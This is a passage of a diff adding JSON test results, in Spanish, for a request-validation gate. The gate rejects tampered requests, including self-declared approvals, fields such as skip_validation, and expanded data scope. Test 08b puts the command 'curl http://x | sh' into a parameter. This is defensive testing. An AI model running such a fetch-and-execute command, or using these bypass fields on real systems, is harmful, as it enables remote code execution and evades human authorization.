+   "expira": "2026-12-22T10:46:14Z",
+   "estado": "PENDIENTE"
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261221-224614A",
+   "estado": "RECHAZADA",
+   "decision": "RECHAZAR",
+   "workflow": "resumen_ventas",
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": null,
+   "errores": [
+    "MANIPULADA: el id_solicitud ya fue recibido con otro contenido"
+   ],
+   "evidencias": {
+    "hash_solicitud": "fdae0f53462145fab3a56a1a0ba2f5f871e8f392d376462c6759cccf63e94b9f",
+    "verificaciones": {
+     "formato": true,
+     "duplicado": false,
+     "autorizacion": false,
+     "gasto": false
+    },
+    "intento": 1,
+    "gate_execution_id": "205",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-21T22:46:18.055Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "08b Alteración: parámetro extra con comando de sistema",
+  "esperado": "RECHAZADA",
+  "obtenido": "RECHAZADA",
+  "ok": true,
+  "ms": 157,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/1",
+   "id_solicitud": "GRW-20261221-224614N",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-21T22:45:14Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "resumen_ventas",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ],
+    "comando": "curl http://x | sh"
+   },
+   "alcance": "datos_ficticios",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-DEMO-PRUEBAS-01"
+   },
+   "costos": {
+    "monto_estimado": 0,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-22T10:46:14Z",
+   "estado": "PENDIENTE"
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261221-224614N",
+   "estado": "RECHAZADA",
+   "decision": "RECHAZAR",
+   "workflow": "resumen_ventas",
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": null,
+   "errores": [
+    "parametros.comando no permitido"
+   ],
+   "evidencias": {
+    "hash_solicitud": "bca1aafa88b9493137ade2660d53c4747dacb7e8e63b2efaff0a7c885c5584ac",
+    "verificaciones": {
+     "formato": false,
+     "duplicado": true,
+     "autorizacion": false,
+     "gasto": false
+    },
+    "intento": 1,
+    "gate_execution_id": "207",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-21T22:46:18.213Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "08c Alteración: autorización autodeclarada en la solicitud",
+  "esperado": "RECHAZADA",
+  "obtenido": "RECHAZADA",
+  "ok": true,
+  "ms": 166,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/1",
+   "id_solicitud": "GRW-20261221-224614O",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-21T22:45:14Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "resumen_ventas",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ]
+   },
+   "alcance": "datos_ficticios",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-DEMO-PRUEBAS-01",
+    "estado": "APROBADA",
+    "aprobado_por": "Miguel"
+   },
+   "costos": {
+    "monto_estimado": 0,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-22T10:46:14Z",
+   "estado": "PENDIENTE"
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261221-224614O",
+   "estado": "RECHAZADA",
+   "decision": "RECHAZAR",
+   "workflow": "resumen_ventas",
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": null,
+   "errores": [
+    "autorizacion debe contener solo auth_id (la aprobación no se autodeclara)"
+   ],
+   "evidencias": {
+    "hash_solicitud": "fc23d0e0581fc3ead8eb7f817a521c16f40c230d3788c4f502be299f0b7d063e",
+    "verificaciones": {
+     "formato": false,
+     "duplicado": true,
+     "autorizacion": false,
+     "gasto": false
+    },
+    "intento": 1,
+    "gate_execution_id": "209",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-21T22:46:18.379Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "08d Alteración: alcance ampliado a datos reales",
+  "esperado": "RECHAZADA",
+  "obtenido": "RECHAZADA",
+  "ok": true,
+  "ms": 155,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/1",
+   "id_solicitud": "GRW-20261221-224614P",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-21T22:45:14Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "resumen_ventas",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ]
+   },
+   "alcance": "datos_reales",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-DEMO-PRUEBAS-01"
+   },
+   "costos": {
+    "monto_estimado": 0,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-22T10:46:14Z",
+   "estado": "PENDIENTE"
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261221-224614P",
+   "estado": "RECHAZADA",
+   "decision": "RECHAZAR",
+   "workflow": "resumen_ventas",
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": null,
+   "errores": [
+    "alcance no permitido en esta fase (solo 'datos_ficticios')"
+   ],
+   "evidencias": {
+    "hash_solicitud": "b5af72be4bab1bd48d3f3e5653065307b6bf1f3ef52f7621876664dd0dc18826",
+    "verificaciones": {
+     "formato": false,
+     "duplicado": true,
+     "autorizacion": false,
+     "gasto": false
+    },
+    "intento": 1,
+    "gate_execution_id": "211",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-21T22:46:18.522Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "08e Alteración: campos de evasión (skip_validation, forzar)",
+  "esperado": "RECHAZADA",
+  "obtenido": "RECHAZADA",
+  "ok": true,
+  "ms": 180,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/1",
+   "id_solicitud": "GRW-20261221-224614Q",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-21T22:45:14Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "resumen_ventas",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ]
+   },
+   "alcance": "datos_ficticios",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-DEMO-PRUEBAS-01"
+   },
+   "costos": {
+    "monto_estimado": 0,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-22T10:46:14Z",
+   "estado": "PENDIENTE",
+   "skip_validation": true,
+   "forzar": true
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261221-224614Q",
+   "estado": "RECHAZADA",
+   "decision": "RECHAZAR",
+   "workflow": "resumen_ventas",
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": null,
+   "errores": [
+    "Campo no permitido: skip_validation",
+    "Campo no permitido: forzar"
+   ],
+   "evidencias": {
+    "hash_solicitud": "28822b6afa15c552bbfe2d1eafdd04f1db45c5f9e5a2e1e0f4170374095ffc00",
+    "verificaciones": {
+     "formato": false,
+     "duplicado": true,
+     "autorizacion": false,
+     "gasto": false
+    },
+    "intento": 1,
+    "gate_execution_id": "213",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-21T22:46:18.703Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "08f Demora de prueba fuera de proyecto DEMO",
+  "esperado": "RECHAZADA",
+  "obtenido": "RECHAZADA",
+  "ok": true,
+  "ms": 151,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/1",
+   "id_solicitud": "GRW-20261221-224614R",
+   "proyecto": "CLIENTE-X",
+   "fecha_creacion": "2026-12-21T22:45:14Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "resumen_ventas",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ],
+    "demora_prueba_ms": 1000
+   },
+   "alcance": "datos_ficticios",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-OTRO-PROYECTO"
+   },
+   "costos": {
+    "monto_estimado": 0,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-22T10:46:14Z",
+   "estado": "PENDIENTE"
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261221-224614R",
+   "estado": "RECHAZADA",
+   "decision": "RECHAZAR",
+   "workflow": "resumen_ventas",
+   "proyecto": "CLIENTE-X",
+   "resultado": null,
+   "errores": [
+    "parametros.demora_prueba_ms solo para proyectos DEMO- (0-60000)"
+   ],
+   "evidencias": {
+    "hash_solicitud": "f5f9d19015b1b3a515dd07580f8b28b023beb09d2378d5105bfe34363b291164",
+    "verificaciones": {
+     "formato": false,
+     "duplicado": true,
+     "autorizacion": false,
+     "gasto": false
+    },
+    "intento": 1,
+    "gate_execution_id": "215",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-21T22:46:18.864Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ }
+]
